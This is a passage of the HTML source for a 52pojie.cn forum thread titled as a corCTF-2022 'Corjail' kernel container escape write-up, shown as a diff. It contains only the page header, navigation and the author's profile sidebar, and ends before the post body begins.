@@ -1,0 +1,3492 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="gbk" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta name="renderer" content="webkit" />
+<meta http-equiv="X-UA-Compatible" content="IE=edge" />
+<title>corCTF-2022:Corjail-内核容器逃逸 - 吾爱破解 - 52pojie.cn </title>
+<link href="https://www.52pojie.cn/thread-1849189-1-1.html" rel="canonical" />
+<link rel="preconnect" href="https://static.52pojie.cn" crossorigin>
+<link rel="preconnect" href="https://avatar.52pojie.cn">
+<link rel="preconnect" href="https://attach.52pojie.cn">
+<meta name="keywords" content="corCTF-2022:Corjail-内核容器逃逸" />
+<meta name="description" content="[md]# corCTF2022-corjail出题人D3V17关于本题的文章在[这里](https://syst3mfailure.io/corjail/)由于这是本人第一次写有关于Linux kernel+Docker escape的题型， ... " />
+<meta name="generator" content="Discuz!" />
+<meta name="MSSmartTagsPreventParsing" content="True" />
+<meta http-equiv="MSThemeCompatible" content="Yes" />
+<base href="https://www.52pojie.cn/" />
+<link rel="mask-icon" href="/favicon.svg">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="apple-touch-icon" href="apple-touch-icon.png">
+<link rel="apple-touch-icon" size="180x180" href="apple-touch-icon.png">
+<link rel="apple-touch-icon" size="167x167" href="apple-touch-icon-167x167.png">
+<link rel="apple-touch-icon" size="152x152" href="apple-touch-icon-152x152.png"><link rel="stylesheet" type="text/css" href="https://static.52pojie.cn/cache/style_1_common.css?ynO" /><link rel="stylesheet" type="text/css" href="https://static.52pojie.cn/cache/style_1_forum_viewthread.css?ynO" /><link rel="stylesheet" id="css_extstyle" type="text/css" href="./template/default/style/t5/style.css" />
+
+<meta name="application-name" content="吾爱破解 - 52pojie.cn" />
+<meta name="msapplication-tooltip" content="吾爱破解 - 52pojie.cn" />
+<meta name="msapplication-task" content="name=门户;action-uri=https://www.52pojie.cn/portal.php;icon-uri=https://static.52pojie.cn/static/image/common/portal.ico" />
+<meta name="msapplication-task" content="name=网站;action-uri=https://www.52pojie.cn/forum.php;icon-uri=https://static.52pojie.cn/static/image/common/bbs.ico" />
+<link rel="archives" title="吾爱破解 - 52pojie.cn" href="https://www.52pojie.cn/archiver/" />
+<link rel="stylesheet" id="css_widthauto" type="text/css" href='https://static.52pojie.cn/cache/style_1_widthauto.css?ynO' />
+
+
+<link rel="stylesheet" id="css_responsive" type="text/css" href='https://static.52pojie.cn/cache/style_1_responsive.css?ynO' />
+
+</head>
+
+<body id="nv_forum" class="pg_viewthread" onkeydown="if(event.keyCode==27) return false;">
+<div id="append_parent"></div><div id="ajaxwaitid"></div>
+<div id="toptb" class="cl">
+<div class="wp">
+<div class="z"><a href="https://space.bilibili.com/544451485" target="_blank"  rel="nofollow">官方bilibili</a><a href="thread-582852-1-1.html" target="_blank"  style="color: red">Windows破解入门</a><a href="thread-408645-1-1.html" target="_blank"  style="color: red">Android逆向入门</a></div>
+<div class="y">
+<a id="switchblind" href="javascript:;" onclick="toggleBlind(this)" title="开启辅助访问" class="switchblind"></a>
+<a href="thread-2117334-1-1.html" title="修复各种访问不了论坛、访问论坛异常、验证码异常等各种问题的大杀器！" target="_blank" >【网络诊断修复工具】</a><a href="javascript:;" id="switchwidth" onclick="widthauto(this)" title="切换到窄版" class="switchwidth">切换到窄版</a>
+<a id="sslct" href="javascript:;" onmouseover="delayShow(this, function() {showMenu({'ctrlid':'sslct','pos':'34!'})});">切换风格</a></div>
+</div>
+</div>
+
+<ul id="myprompt_menu" class="p_pop" style="display: none;" disautofocus="true">
+<li><a href="home.php?mod=space&amp;do=pm" id="pm_ntc" style="background-repeat: no-repeat; background-position: 0 50%;"><em class="prompt_news_0"></em>消息</a></li>
+<li><a href="home.php?mod=follow&amp;do=follower"><em class="prompt_follower_0"></em>新听众</a></li>
+<li class="ignore_noticeli"><a href="javascript:;" onclick="setcookie('ignore_notice', 1);hideMenu('myprompt_menu')" title="暂不提醒"><em class="ignore_notice"></em></a></li>
+</ul>
+<div id="sslct_menu" class="cl p_pop" style="display: none;">
+<span class="sslct_btn" onclick="extstyle('./template/default/style/t1')" title="红"><i style='background:#BA350F'></i></span>
+<span class="sslct_btn" onclick="extstyle('./template/default/style/t2')" title="青"><i style='background:#429296'></i></span>
+<span class="sslct_btn" onclick="extstyle('./template/default/style/t3')" title="橙"><i style='background:#FE9500'></i></span>
+<span class="sslct_btn" onclick="extstyle('./template/default/style/t4')" title="紫"><i style='background:#9934B7'></i></span>
+<span class="sslct_btn" onclick="extstyle('./template/default/style/t5')" title="蓝"><i style='background:#0053B9'></i></span>
+</div>
+<ul id="myitem_menu" class="p_pop" style="display: none;">
+<li><a href="forum.php?mod=guide&amp;view=my">帖子</a></li>
+<li><a href="home.php?mod=space&amp;do=favorite&amp;view=me">收藏</a></li>
+<li><a href="home.php?mod=space&amp;do=friend">好友</a></li>
+</ul>
+<div id="qmenu_menu" class="p_pop " style="display: none;">
+<ul class="cl nav"><li><a href="forum.php?mod=guide" style="background-image:url(https://static.52pojie.cn/static/image/feed/guide_b.png) !important">导读</a></li>
+<li><a href="forum.php?mod=guide&view=my" style="background-image:url(https://static.52pojie.cn/static/image/feed/thread_b.png) !important">帖子</a></li>
+<li><a href="home.php?mod=space&do=favorite&view=me" style="background-image:url(https://static.52pojie.cn/static/image/feed/favorite_b.png) !important">收藏</a></li>
+<li><a href="forum.php?mod=collection&op=my" style="background-image:url(https://static.52pojie.cn/static/image/feed/collection_b.png) !important">淘帖</a></li>
+<li><a href="home.php?mod=medal" style="background-image:url(https://static.52pojie.cn/static/image/feed/medal_b.png) !important">勋章</a></li>
+<li><a href="home.php?mod=task" style="background-image:url(https://static.52pojie.cn/static/image/feed/task_b.png) !important">任务</a></li>
+<li><a href="home.php?mod=space&do=friend" style="background-image:url(https://static.52pojie.cn/static/image/feed/friend_b.png) !important">好友</a></li>
+<li><a href="misc.php?mod=ranklist" style="background-image:url(https://static.52pojie.cn/static/image/feed/ranklist_b.png) !important">排行榜</a></li>
+<li><a href="home.php?mod=spacecp&ac=credit&op=buy" title="论坛币捐助充值入口。" style="background-image:url(https://static.52pojie.cn/static/image/feed/money.png) !important">充值</a></li>
+</ul>
+<div id="fjump_menu" class="btda"></div></div><div id="hd">
+<div class="wp">
+<div class="hdc cl"><h2><a href="./" title="吾爱破解 - 52pojie.cn"><img src="https://static.52pojie.cn/static/image/common/logo.png" alt="吾爱破解 - 52pojie.cn" border="0" /></a></h2><div id="um">
+<div class="avt y"><a href="home.php?mod=space&amp;uid=2100046"><img src="https://avatar.52pojie.cn/data/avatar/002/10/00/46_avatar_small.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_small.gif'" /></a></div>
+<p>
+<strong class="vwmy qq"><a href="home.php?mod=space&amp;uid=2100046" target="_blank" title="访问我的空间">无名</a></strong>
+<span class="pipe">|</span><a href="home.php?mod=space&amp;do=reward&amp;view=me" id="rewards" class="showmenu a" onmouseover="showMenu({'ctrlid':'rewards'})"><em class="showtipex"></em>悬赏</a><span class="pipe">|</span>
+<a href="javascript:;" id="myitem" class="showmenu" onmouseover="showMenu({'ctrlid':'myitem'});">我的</a>
+<span class="pipe">|</span><a href="home.php?mod=spacecp">设置</a>
+<span class="pipe">|</span><a href="home.php?mod=space&amp;do=pm" id="pm_ntc">消息</a>
+<span class="pipe">|</span><a href="home.php?mod=space&amp;do=notice" id="myprompt" class="a showmenu" onmouseover="showMenu({'ctrlid':'myprompt'});">提醒</a><span id="myprompt_check"></span>
+<span class="pipe">|</span><a href="member.php?mod=logging&amp;action=logout&amp;formhash=016523f8">退出</a>
+</p>
+<p>
+<img src="https://static.52pojie.cn/static/image/common/wbs.png" class="qq_bind" align="absmiddle" alt=""></a> <span class="pipe">|</span><a href="home.php?mod=spacecp&amp;ac=credit&amp;showcredit=1" id="extcreditmenu" onmouseover="delayShow(this, showCreditmenu);" class="showmenu">积分: 1346</a>
+<span class="pipe">|</span><a href="home.php?mod=spacecp&amp;ac=usergroup" id="g_upmine" class="showmenu" onmouseover="delayShow(this, showUpgradeinfo)">用户组: 凤毛麟角</a>
+</p>
+</div>
+</div>
+
+<div id="nv">
+<a href="javascript:;" id="qmenu" onmouseover="delayShow(this, function () {showMenu({'ctrlid':'qmenu','pos':'34!','ctrlclass':'a','duration':2});showForummenu(59);})">快捷导航</a>
+<ul><li id="mn_portal" ><a href="portal.php" hidefocus="true" title="吾爱破解门户"  >门户<span>吾爱破解门户</span></a></li><li class="a" id="mn_forum" ><a href="/" hidefocus="true" title="吾爱破解论坛"  >网站<span>吾爱破解论坛</span></a></li><li id="mn_Na063" onmouseover="showMenu({'ctrlid':this.id,'ctrlclass':'hover','duration':2})"><a href="forum.php?mod=guide&view=newthread" hidefocus="true" title="吾爱破解论坛新帖导读"   style="color: yellow">新帖<span>吾爱破解论坛新帖导读</span></a></li><li id="mn_forum_11" ><a href="forum.php?mod=collection" hidefocus="true" title="吾爱破解文章专辑列表"  >专辑<span>吾爱破解文章专辑列表</span></a></li><li id="mn_home_4" onmouseover="showMenu({'ctrlid':this.id,'ctrlclass':'hover','duration':2})"><a href="home.php" hidefocus="true" title="Space"  >家园<span>Space</span></a></li><li id="mn_N12a7" ><a href="misc.php?mod=ranklist" hidefocus="true" title="吾爱破解排行榜"  >排行榜<span>吾爱破解排行榜</span></a></li><li id="mn_N05be" ><a href="thread-143136-1-1.html" hidefocus="true" title="吾爱破解论坛总版规" target="_blank"  >总版规<span>吾爱破解论坛总版规</span></a></li><li id="mn_N34c9" ><a href="forum-15-1.html" hidefocus="true" title="吾爱破解论坛欢迎大家积极举报违规帖子!" target="_blank"  >投诉举报<span>吾爱破解论坛欢迎大家积极举报违规帖子!</span></a></li><li id="mn_Na678" onmouseover="showMenu({'ctrlid':this.id,'ctrlclass':'hover','duration':2})"><a href="https://down.52pojie.cn" hidefocus="true" title="爱盘，在线破解工具包，实时提供最新逆向资源！" target="_blank"   style="font-weight: bold;color: yellow">爱盘<span>爱盘，在线破解工具包，实时提供最新逆向资源！</span></a></li><li id="mn_N0a2c" ><a href="misc.php?mod=faq" hidefocus="true" title="吾爱破解论坛常见问题解答中心"  >帮助<span>吾爱破解论坛常见问题解答中心</span></a></li></ul>
+<a id="pjf_nw" class="pjf-mh" href="javascript:;" title="关注微信" data-qr="https://attach.52pojie.cn/weixin.jpg" data-t="关注官方微信：吾爱破解论坛" data-id="pojie_52" data-il="微信号:" data-cb="复制" data-ok="已复制" data-p="获取论坛最新信息，支持一键签到！"><em class="pjf-i pjf-i-wx"></em>关注微信</a></div>
+<ul class="p_pop h_pop" id="mn_Na063_menu" style="display: none"><li><a href="home.php?mod=follow&view=follow" hidefocus="true" target="_blank"  style="color: red">关注人的新帖</a></li><li><a href="forum.php?mod=guide&view=tech" hidefocus="true" target="_blank"  style="color: blue">技术新帖合集</a></li><li><a href="forum.php?mod=guide&view=soft" hidefocus="true" target="_blank"  style="color: green">最新软件合集</a></li><li><a href="forum.php?mod=forumdisplay&fid=2&filter=author&orderby=dateline" hidefocus="true" target="_blank" >原创发布新贴</a></li><li><a href="forum.php?mod=forumdisplay&fid=5&filter=author&orderby=dateline" hidefocus="true" target="_blank" >脱壳破解新帖</a></li><li><a href="forum.php?mod=forumdisplay&fid=65&filter=author&orderby=dateline" hidefocus="true" target="_blank" >移动安全新帖</a></li><li><a href="forum.php?mod=forumdisplay&fid=32&filter=author&orderby=dateline" hidefocus="true" target="_blank" >病毒分析新帖</a></li><li><a href="forum.php?mod=forumdisplay&fid=59&filter=author&orderby=dateline" hidefocus="true" target="_blank" >软件调试新贴</a></li><li><a href="forum.php?mod=forumdisplay&fid=6&filter=author&orderby=dateline" hidefocus="true" target="_blank" >动画发布新帖</a></li><li><a href="forum.php?mod=forumdisplay&fid=24&filter=author&orderby=dateline" hidefocus="true" target="_blank" >编程语言新帖</a></li></ul><ul class="p_pop h_pop" id="mn_home_4_menu" style="display: none"><li><a href="home.php?mod=spacecp&ac=invite" hidefocus="true" title="通过购买邀请码邀请好友注册论坛"  style="font-weight: bold;color: red">邀请好友注册</a></li></ul><div class="p_pop h_pop" id="mn_userapp_menu" style="display: none"></div><ul class="p_pop h_pop" id="mn_Na678_menu" style="display: none"><li><a href="https://down.52pojie.cn/Tools/" hidefocus="true" target="_blank" >Tools</a></li><li><a href="https://down.52pojie.cn/Logo/" hidefocus="true" target="_blank" >吾爱破解Logo</a></li><li><a href="https://down.52pojie.cn/Logo/Wallpaper/" hidefocus="true" target="_blank" >吾爱破解桌面壁纸</a></li><li><a href="https://down.52pojie.cn/%E5%90%BE%E7%88%B1%E7%A0%B4%E8%A7%A3%E8%A7%86%E9%A2%91%E6%95%99%E7%A8%8B/" hidefocus="true" target="_blank" >吾爱破解视频教程</a></li><li><a href="https://down.52pojie.cn/%E5%90%BE%E7%88%B1%E7%A0%B4%E8%A7%A3%E8%AE%BA%E5%9D%9B%E7%B2%BE%E5%8D%8E%E9%9B%86/" hidefocus="true" target="_blank" >吾爱破解论坛精华集</a></li><li><a href="https://down.52pojie.cn/Tools/Debuggers/" hidefocus="true" target="_blank" >吾爱破解专用版Ollydbg</a></li></ul><ul class="p_pop h_pop" id="mn_Ndb2c_menu" style="display: none"><li><a href="forum.php?mod=forumdisplay&fid=15&filter=typeid&typeid=182&orderby=dateline" hidefocus="true" >处理举报贴</a></li><li><a href="forum.php?mod=forumdisplay&fid=72&filter=author&orderby=dateline" hidefocus="true" >处理站务贴</a></li><li><a href="forum.php?mod=forumdisplay&fid=66&filter=author&orderby=dateline" hidefocus="true" >处理福利贴</a></li><li><a href="forum.php?mod=forumdisplay&fid=10&filter=author&orderby=dateline" hidefocus="true" >处理水区贴</a></li><li><a href="forum-23-1.html" hidefocus="true" >办公区</a></li><li><a href="forum-34-1.html" hidefocus="true" >证据区</a></li></ul><div id="mu" class="cl">
+</div><div class="comiis_nav">
+   <ul class="nav_ico02">
+<li><A href="forum-2-1.html" target="_blank" title="吾爱破解坛友原创作品展示，包含Windows原创工具，也有Android、iOS和Mac OS程序相应的原创程序！"><font color="green">原创发布区</font></A></li>
+<li><A href="forum-16-1.html" target="_blank" title="精品软件推荐，软件交流天地，汇集众多精彩评论，热心会员每日更新。找你所需要的，给你我分享的！">精品软件区</A></li>
+<li><A href="forum-4-1.html" target="_blank" title="加密解密相关软件发布区，包含最新最全的软件加密解密相关工具，工欲善其事必先利其器！"><font color="green">逆向资源区</font></A></li>
+<li><A href="forum-10-1.html" target="_blank" title="据说人滴祖先生活在水里">水漫金山区</A></li>
+<li><A href="forum-50-1.html" target="_blank" title="你的计算机又受到病毒的侵扰使你不知所措了？不要着急，让我们一起帮助你解决问题！"><font color="green">病毒救援区</font></A></li>
+<li><A href="forum-66-1.html" target="_blank" title="福利资讯、经验分享">福利经验区</A></li>
+   </ul>
+   <ul class="nav_ico03">
+<li><A href="forum-5-1.html" target="_blank" title="讨论Windows软件脱壳分析、软件逆向分析、代码逆向改造、虚拟机加密分析，也包括Mac OS等其他平台程序逆向分析一切尽在此！"><font color="blue">脱壳破解区</font></A></li>
+<li><A href="forum-65-1.html" target="_blank" title="讨论Android软件脱壳分析、Android软件逆向分析、Android系统安全分析、Android软件加密分析，当然iOS等移动程序逆向分析一切尽在此！"><font color="red"><B>移动安全区</B></font></A></li>
+<li><A href="forum-32-1.html" target="_blank" title="分析研究病毒木马技术，预防病毒木马，查杀病毒木马"><font color="blue">病毒分析区</font></A></li>
+<li><A href="forum-24-1.html" target="_blank" title="学习编程探讨编程技巧，共同分享程序源代码">编程语言区</A></li>
+<li><A href="forum-6-1.html" target="_blank" title="软件脱壳、软件汉化、软件逆向相关动画教程，学习心得分享。在这里我们可以携手并进，是我们汲取知识的伟大航路！"><font color="blue">动画发布区</font></A></li>
+<li><A href="forum-41-1.html" target="_blank" title="工欲善其事 必先利其器，从这里能找到你想要的利器">安全工具区</A></li>
+   </ul>
+   <ul class="nav_ico01">
+<li><A href="forum-13-1.html" target="_blank" title="开放注册信息，版块调整公告，站点信息发布，会员违规处理等"><font color="red"><B>站点公告</B></font></A></li>
+<li><A href="thread-147931-1-1.html" target="_blank" title="【吾爱破解站点导航帖】 - [让你快速融入吾爱破解大家庭]">站点导航</A></li>
+<li><A href="thread-143136-1-1.html" target="_blank" title="吾爱破解站点总版规！"><font color="blue"><B>站点总版规</B></font></A></li>
+<li><a href="forum-25-1.html" target="_blank" title="会员、版主、勋章、友情链接申请，发帖前请认真阅读本版规则！本区可以匿名发帖、跟帖相应的申请！">申请专区</a></li>
+<li><A href="forum-39-1.html" target="_blank" title="此版块只允许发布招聘和求职相关信息！本区可以匿名发帖，欢迎正规公司前来发布招聘信息！"><font color="green"><B>招聘求职</B></font></A></li>
+<li><A href="thread-309877-1-1.html" target="_blank" title=" 版规速读，主要关于如何给自己加违规和如何消违规"><B>违规怎么办</B></A></li>
+   </ul>
+   <ul class="nav_ico04" style="width:80px;">
+<li><A href="misc.php?mod=faq" target="_blank" title="有什么问题来这里看看吧，这里有你想知道的内容！"><font color="blue"><B>站点帮助</B></font></A></li>
+<li><A href="forum-72-1.html" target="_blank" title="如果你对我们有什么意见或者建议，请在此提出">站务处理</A></li>
+   </ul>
+</div>
+<div id="scbar" class="cl">
+<form id="scbar_form" method="post" autocomplete="off" onsubmit="searchFocus($('scbar_txt'))" action="search.php?searchsubmit=yes" target="_blank">
+<input type="hidden" name="mod" id="scbar_mod" value="search" />
+<input type="hidden" name="formhash" value="016523f8" /><input type="hidden" name="srchtype" value="title" />
+<input type="hidden" name="srhfid" value="59" />
+<input type="hidden" name="srhlocality" value="forum::viewthread" />
+<table cellspacing="0" cellpadding="0">
+<tr>
+<td class="scbar_icon_td"></td>
+<td class="scbar_txt_td"><input type="text" name="srchtxt" id="scbar_txt" autocomplete="off" x-webkit-speech speech /></td>
+<td class="scbar_type_td"><a href="javascript:;" id="scbar_type" class="xg1" onclick="showMenu(this.id)" hidefocus="true">搜索</a></td>
+<td class="scbar_btn_td"><button type="submit" name="searchsubmit" id="scbar_btn" sc="1" class="pn pnc" value="true"><strong class="xi2">搜索</strong></button></td>
+<td class="scbar_hot_td">
+<div id="scbar_hot">
+<strong class="xw1">热搜: </strong>
+
+<a href="search.php?mod=forum&amp;srchtxt=ctf&amp;formhash=016523f8&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">ctf</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%D0%C2%CA%D6&amp;formhash=016523f8&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">新手</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%CD%D1%BF%C7&amp;formhash=016523f8&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">脱壳</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=%BD%CC%B3%CC&amp;formhash=016523f8&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">教程</a>
+
+
+
+<a href="search.php?mod=forum&amp;srchtxt=Crackme&amp;formhash=016523f8&amp;searchsubmit=true&amp;source=hotsearch" target="_blank" class="xi2" sc="1">Crackme</a>
+
+</div>
+</td>
+</tr>
+</table>
+</form>
+</div>
+<ul id="scbar_type_menu" class="p_pop" style="display: none;"><li><a href="javascript:;" rel="curforum" fid="59" >本版</a></li><li><a href="javascript:;" rel="forum" class="curtype">帖子</a></li><li><a href="javascript:;" rel="user">用户</a></li></ul>
+
+</div>
+</div>
+
+<style id="pje_css">.pje-tag{font-weight:600}.pje-self{color:#ea8600}.pje-lz{color:#dc2626}@media(max-width:640px){#ntcwin.popuptext{left:12px!important;right:12px!important;width:auto!important}#ntcwin.popuptext .popupcredit{width:100%;background:#3a81c4;border:1px solid #0264ca;border-radius:6px;box-shadow:0 4px 12px rgba(0,0,0,.22)}#ntcwin.popuptext .pc_l,#ntcwin.popuptext .pc_r{display:none}#ntcwin.popuptext .pc_c{width:auto;height:auto;line-height:1.5;background:none;padding:10px 14px}#ntcwin.popuptext .pc_inner{white-space:normal;word-break:break-word;height:auto;line-height:1.5;background:none;text-align:center}#ntcwin.popuptext .pc_inner i{margin-right:0;font-size:13px;color:#fff}}</style><link rel="stylesheet" id="pjf_css" href="source/plugin/pojie52_float/static/float.css?v=1.2.2"><link rel="stylesheet" href="https://static.52pojie.cn/highlight/ir-black.min.css" /><link rel="stylesheet" href="source/plugin/zxsq_code/css/code.css" /><link rel="stylesheet" href="https://lib.baomitu.com/tocbot/4.18.0/tocbot.min.css"><link rel="stylesheet" href="https://static.52pojie.cn/highlight/markdown.min.css" /><div id="zxsq-markdown-code-tools" style="display:none"><span class="show">显示代码</span><span class="hide">隐藏代码</span><span class="copy">复制代码</span><span class="copysucc">代码已复制到剪贴板</span></div><style>
+	a#rewards {
+		margin-right: 2px !important;
+		padding-top: 3px;
+		padding-bottom: 3px;
+		padding-left: 10px;
+		color: #333;
+			}
+		em.showtipex, em.showtipli {
+		position: relative;
+	}
+	em.showtipli {
+		right: calc(50% - 50px);
+	}
+	</style>
+<ul id="rewards_menu" class="p_pop" style="display: none;">
+		<li><a href="forum.php?mod=forumdisplay&amp;fid=8&amp;filter=specialtype&amp;specialtype=reward&amp;rewardtype=1" title="帮助坛友解决问题，同时争取论坛积分" target="_blank">挣悬赏</a></li>
+		<li class="noreward"><a href="home.php?mod=space&amp;do=reward&amp;view=me&amp;flag=1" title="请尽快完结您的悬赏" target="_blank">未完结</a></li>
+		<li><a href="thread-2083678-1-1.html" title="可按撤销规则回帖申请撤销" target="_blank">撤销悬赏</a></li>
+	</ul>
+
+<div id="wp" class="wp">
+
+
+
+
+
+
+<style id="diy_style" type="text/css"></style>
+<div id="diynavtop" class="area"></div>
+<div id="pt" class="bm cl">
+<div class="z">
+<a href="./" class="nvhm" title="首页">吾爱破解 - 52pojie.cn</a><em>&raquo;</em><a href="/">网站</a> <em>&rsaquo;</em> <a href="forum.php?gid=1">【 软件安全 】</a> <em>&rsaquo;</em> <a href="forum.php?mod=forumdisplay&amp;fid=59&amp;page=1&filter=digest&digest=1">『软件调试区』</a> <em>&rsaquo;</em> <a href="thread-1849189-1-1.html">corCTF-2022:Corjail-内核容器逃逸</a>
+</div>
+</div>
+
+<style id="diy_style" type="text/css"></style>
+<div class="wp">
+<div id="diy1" class="area"></div>
+</div>
+
+<div id="ct" class="wp cl">
+<div id="pgt" class="pgs mbm cl ">
+<div class="pgt"><div class="pg"><strong>1</strong><a href="forum.php?mod=viewthread&tid=1849189&extra=page%3D1%26filter%3Ddigest%26digest%3D1&amp;page=2">2</a><label><input type="text" name="custompage" class="px" size="2" title="输入页码，按回车快速跳转" value="1" onkeydown="if(event.keyCode==13) {window.location='forum.php?mod=viewthread&tid=1849189&extra=page%3D1%26filter%3Ddigest%26digest%3D1&amp;page='+this.value;; doane(event);}" /><span title="共 2 页"> / 2 页</span></label><a href="forum.php?mod=viewthread&tid=1849189&extra=page%3D1%26filter%3Ddigest%26digest%3D1&amp;page=2" class="nxt">下一页</a></div></div>
+<span class="y pgb" id="visitedforums" onmouseover="$('visitedforums').id = 'visitedforumstmp';this.id = 'visitedforums';showMenu({'ctrlid':this.id,'pos':'34'})"><a href="forum.php?mod=forumdisplay&amp;fid=59&amp;page=1&filter=digest&digest=1">返回列表</a></span>
+<a id="newspecial" onmouseover="$('newspecial').id = 'newspecialtmp';this.id = 'newspecial';showMenu({'ctrlid':this.id})" onclick="showWindow('newthread', 'forum.php?mod=post&action=newthread&fid=59')" href="javascript:;" title="发新帖"><img src="https://static.52pojie.cn/static/image/common/pn_post.png" alt="发新帖" /></a></div>
+
+<ul class="p_pop" id="newspecial_menu" style="display: none">
+<li><a href="forum.php?mod=post&amp;action=newthread&amp;fid=59">发表帖子</a></li><li class="poll"><a href="forum.php?mod=post&amp;action=newthread&amp;fid=59&amp;special=1">发起投票</a></li></ul>
+
+
+<div id="postlist" class="pl bm">
+<table cellspacing="0" cellpadding="0">
+<tr>
+<td class="pls ptn pbn">
+<div class="hm ptn">
+<span class="xg1">查看:</span> <span class="xi1">8256</span><span class="pipe">|</span><span class="xg1">回复:</span> <span class="xi1">12</span>
+</div>
+</td>
+<td class="plc ptm pbn vwthd">
+<div class="y">
+<a href="forum.php?mod=redirect&amp;goto=nextoldset&amp;tid=1849189" title="上一主题"><img src="https://static.52pojie.cn/static/image/common/thread-prev.png" alt="上一主题" class="vm" /></a>
+<a href="forum.php?mod=redirect&amp;goto=nextnewset&amp;tid=1849189" title="下一主题"><img src="https://static.52pojie.cn/static/image/common/thread-next.png" alt="下一主题" class="vm" /></a>
+</div>
+<span class="xg1 side_btn">
+<a onclick="setcookie('close_leftinfo', 1);location.reload();" title="收起左侧" class="btn_s_close" href="javascript:;"><img src="https://static.52pojie.cn/static/image/common/control_l.png" alt="收起左侧" class="vm" /></a>
+</span>
+<h1 class="ts">
+<a href="forum.php?mod=forumdisplay&amp;fid=59&amp;filter=typeid&amp;typeid=157">[调试逆向]</a>
+<span id="thread_subject">corCTF-2022:Corjail-内核容器逃逸</span>
+</h1>
+<span class="xg1">
+&nbsp;<img src="https://static.52pojie.cn/static/image/common/recommend_1.gif" alt="" title="评价指数 1" />
+<a href="thread-1849189-1-1.html" onclick="return copyThreadUrl(this)" >[复制链接]</a>
+</span>
+</td>
+</tr>
+</table>
+
+
+<table cellspacing="0" cellpadding="0" class="ad">
+<tr>
+<td class="pls">
+</td>
+<td class="plc">
+</td>
+</tr>
+</table><div id="post_48365861" ><div id="threadstamp"><img src="https://static.52pojie.cn/static/image/stamp/001.gif" title="精华" /></div>
+<table id="pid48365861" class="plhin res-postfirst" summary="pid48365861" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="pls" rowspan="2">
+<div id="favatar48365861" class="pls cl favatar">
+<div class="pi">
+<div class="authi"><a href="home.php?mod=space&amp;uid=1925045" target="_blank" rel="nofollow" class="xw1">peiwithhao</a><a href="home.php?mod=spacecp&amp;ac=profile&amp;op=verify&amp;vid=2" target="_blank"><img src="https://attach.52pojie.cn/common/c8/common_2_verify_icon.gif" class="vm" alt="论坛大牛" title="论坛大牛" /></a>
+
+</div>
+</div>
+<div class="p_pop blk bui card_gender_0" id="userinfo48365861" style="display: none; margin-top: -11px;">
+<div class="m z">
+<div id="userinfo48365861_ma"></div>
+</div>
+<div class="i y">
+<div>
+<strong><a href="home.php?mod=space&amp;uid=1925045" target="_blank" class="xi2">peiwithhao</a></strong>
+<em>当前离线</em>
+</div><dt>好友</dt><dd><a href="home.php?mod=space&uid=1925045&do=friend&view=me&from=space" target="_blank" class="xi2">1</a></dd>
+<dt>阅读权限</dt><dd>35</dd>
+<span style="color:Blue;"><dt>听众</dt><dd><a href="home.php?mod=follow&do=follower&uid=1925045" target="_blank" class="xi2">389</a></dd>
+<dt>最后登录</dt><dd>2026-12-19</dd>
+<div class="imicn">
+<a href="https://www.52pojie.cn/home.php?mod=space&amp;amp;amp;amp;amp;uid=1925045" rel="nofollow noopener" target="_blank" title="查看个人网站"><img src="https://static.52pojie.cn/static/image/common/forumlink.gif" alt="查看个人网站" /></a><a href="home.php?mod=space&amp;uid=1925045&amp;do=profile" target="_blank" title="查看详细资料"><img src="https://static.52pojie.cn/static/image/common/userinfo.gif" alt="查看详细资料" /></a>
+</div>
+<div id="avatarfeed"><span id="threadsortswait"></span></div>
+</div>
+</div>
+<div>
+<div class="avatar" onmouseover="showauthor(this, 'userinfo48365861')"><a href="home.php?mod=space&amp;uid=1925045" class="avtm" target="_blank" rel="nofollow"><img src="https://avatar.52pojie.cn/data/avatar/001/92/50/45_avatar_middle.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_middle.gif'" /></a></div>
+</div>
+<div class="tns xg2"><table cellspacing="0" cellpadding="0"><th><p><a href="home.php?mod=space&uid=1925045&do=thread&type=thread&view=me&from=space" class="xi2">47</a></p>主题</th><th><p><a href="home.php?mod=space&uid=1925045&do=thread&type=reply&view=me&from=space" class="xi2">63</a></p>回帖</th><td><p><a href="home.php?mod=space&uid=1925045&do=profile" class="xi2">4385</a></p>积分</td></table></div>
+<p class="side-group"><em><a href="home.php?mod=spacecp&amp;ac=usergroup&amp;gid=14" target="_blank">独树一帜</a></em></p>
+
+<p class="side-star"><span id="g_up48365861" onmouseover="showMenu({'ctrlid':this.id, 'pos':'12!'});"><img src="https://static.52pojie.cn/static/image/common/star_level3.gif" alt="Rank: 6" /><img src="https://static.52pojie.cn/static/image/common/star_level2.gif" alt="Rank: 6" /></span></p>
+<div id="g_up48365861_menu" class="tip tip_4" style="display: none;"><div class="tip_horn"></div><div class="tip_c">独树一帜, 积分 4385, 距离下一级还需 615 积分</div></div>
+
+
+<p class=xg1><a href="thread-1881511-1-1.html" target="_blank"><img src="static/image/common/2023hy.gif" width="130" height="55" title="2023优秀会员" alt="2023优秀会员" /></a></p>
+<dl class="pil cl credit-list">
+  <span class="cr-digest" amount="14">
+    <dt>精华</dt>
+    <dd>14</dd>
+  </span>
+  <span class="cr-ext1" amount="100 点">
+    <dt>威望</dt>
+    <dd>100 点</dd>
+  </span>
+  <span class="cr-ext6" amount="812 点">
+    <dt>热心值</dt>
+    <dd>812 点</dd>
+  </span>
+  <span class="cr-ext4" amount="0 点">
+    <dt>悬赏值</dt>
+    <dd>0 点</dd>
+  </span>
+  <span class="cr-follower">
+    <dt>听众</dt>
+    <dd><a href="home.php?mod=follow&do=follower&uid=1925045" target="_blank" class="xi2">389</a></dd>
+  </span>
+  <span class="cr-ext3" amount="0 点">
+    <dt>贡献值</dt>
+    <dd>0 点</dd>
+  </span>
